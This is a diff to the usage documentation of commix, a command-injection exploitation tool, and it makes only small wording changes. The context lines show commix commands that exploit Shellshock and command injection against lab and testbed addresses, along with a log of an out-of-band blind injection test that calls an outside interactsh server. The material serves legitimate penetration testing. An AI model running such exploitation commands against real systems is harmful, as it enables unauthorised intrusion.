@@ -151,7 +151,7 @@ python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=12
 
 Shellshock-vulnerable CGI endpoint
 
-Commix can directly exploit `Bash` environment variable injection vulnerabilities (commonly known as `Shellshock`) using the `--shellshock` option. This allows detection and exploitation of affected targets by injecting payloads through vulnerable HTTP headers or parameters that influence Bash environment variables.
+Commix can directly exploit `Bash` environment variable injection vulnerabilities (commonly known as `Shellshock`) using the `--shellshock` switch. This allows detection and exploitation of affected targets by injecting payloads through vulnerable HTTP headers or parameters that influence Bash environment variables.
 
 ```bash  
 python commix.py --url="http://192.168.178.4/cgi-bin/status/" --shellshock
@@ -293,7 +293,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" 
 [09:34:04] [info] Setting POST parameter 'addr' for tests.
 [09:34:04] [info] Performing heuristic (basic) test to the POST parameter 'addr'.
 [09:34:06] [info] Using out-of-band 'oast.fun' interactsh server. Use '--oob-server' for a self-hosted one.
-[09:34:11] [info] Heuristic (basic) test shows that POST parameter 'addr' might be injectable (possible operating system: 'Unix-like shell').
+[09:34:11] [info] Heuristic (basic) test shows that POST parameter 'addr' might be injectable (identified command shell: 'POSIX').
 [09:34:11] [info] Testing the out-of-band blind technique, please wait...... (done)
 [09:34:23] [info] POST parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind technique.
 POST parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
